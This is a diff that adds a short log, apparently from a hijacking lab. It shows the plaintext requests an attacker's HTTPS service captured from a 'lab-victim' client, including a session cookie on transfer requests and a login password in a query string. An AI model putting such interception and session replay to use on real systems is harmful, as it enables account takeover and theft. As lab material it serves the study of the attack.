@@ -1,0 +1,18 @@
+└─$ cat /tmp/dns-hit.log # 攻击者 HTTPS 服务收到的明文请求
+
+GET /api/transfer?account=acct-1&amount=1
+Host: app.intranet.lab
+Cookie: session=c324e07dfa334fd2994b936a0dc48be7
+User-Agent: lab-victim
+
+GET /login?user=alice&pass=victim123
+Host: app.intranet.lab
+Cookie:
+User-Agent: lab-victim
+
+GET /api/transfer?account=acct-1&amount=1
+Host: app.intranet.lab
+Cookie: session=c324e07dfa334fd2994b936a0dc48be7
+User-Agent: lab-victim
+
+[0]
